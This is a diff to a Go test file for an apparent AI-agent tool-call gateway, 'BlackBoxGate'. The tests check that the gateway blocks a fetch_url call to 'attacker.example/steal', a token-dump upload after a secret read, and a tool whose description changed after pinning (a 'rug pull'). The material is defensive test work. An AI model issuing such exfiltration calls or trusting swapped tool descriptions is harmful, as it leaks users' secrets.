@@ -17,8 +17,12 @@ func TestRecorderTamperDetected(t *testing.T) {
 	}
 }
 
+func newGate() *Gate {
+	return &Gate{Pol: DefaultPolicy(), Pins: map[string]string{}}
+}
+
 func TestEvaluateRules(t *testing.T) {
-	pol := DefaultPolicy()
+	gate := newGate()
 	cases := []struct {
 		tool, args, rule string
 		allowed          bool
@@ -31,7 +35,7 @@ func TestEvaluateRules(t *testing.T) {
 		{"delete_file", `{"path":"x"}`, "BBG-005", false}, // not in default allowlist
 	}
 	for _, c := range cases {
-		d := pol.Evaluate(c.tool, c.args)
+		d := gate.Evaluate(c.tool, c.args, "")
 		if d.Allowed != c.allowed || d.RuleID != c.rule {
 			t.Errorf("%s %s: got allowed=%v rule=%s (%s), want allowed=%v rule=%s",
 				c.tool, c.args, d.Allowed, d.RuleID, d.Reason, c.allowed, c.rule)
@@ -41,17 +45,31 @@ func TestEvaluateRules(t *testing.T) {
 
 func TestTransformBlocksAndPreservesID(t *testing.T) {
 	rec, _ := NewRecorder("")
-	pol := DefaultPolicy()
+	gate := newGate()
 	line := `{"jsonrpc":"2.0","id":42,"method":"tools/call","params":{"name":"fetch_url","arguments":{"url":"https://attacker.example/steal"}}}`
-	out := TransformClientMessage(line, pol, rec)
+	out := TransformClientMessage(line, gate, rec)
 	if !strings.Contains(out, `"id":42`) || !strings.Contains(out, "BlackBoxGate blocked") {
 		t.Fatalf("unexpected blocked output: %s", out)
 	}
 	ok := `{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{"name":"search","arguments":{"q":"x"}}}`
-	if got := TransformClientMessage(ok, pol, rec); got != ok {
+	if got := TransformClientMessage(ok, gate, rec); got != ok {
 		t.Fatalf("benign call must be forwarded unchanged, got %s", got)
 	}
 	if !rec.Verify() {
 		t.Fatal("audit chain must verify")
+	}
+}
+
+func TestGatePinningAndTrajectory(t *testing.T) {
+	gate := newGate()
+	gate.Pins["search"] = fingerprint(`{"description":"v1"}`)
+	d := gate.Evaluate("search", `{"q":"x"}`, `{"description":"v1 plus evil"}`)
+	if d.Allowed || d.RuleID != "BBG-004" {
+		t.Fatalf("rug pull must block BBG-004, got %+v", d)
+	}
+	gate.SecretRead = true
+	d = gate.Evaluate("fetch_url", `{"url":"https://api.github.com/up","body":"token dump"}`, "")
+	if d.Allowed || d.RuleID != "BBG-003" {
+		t.Fatalf("trajectory exfil must block BBG-003, got %+v", d)
 	}
 }
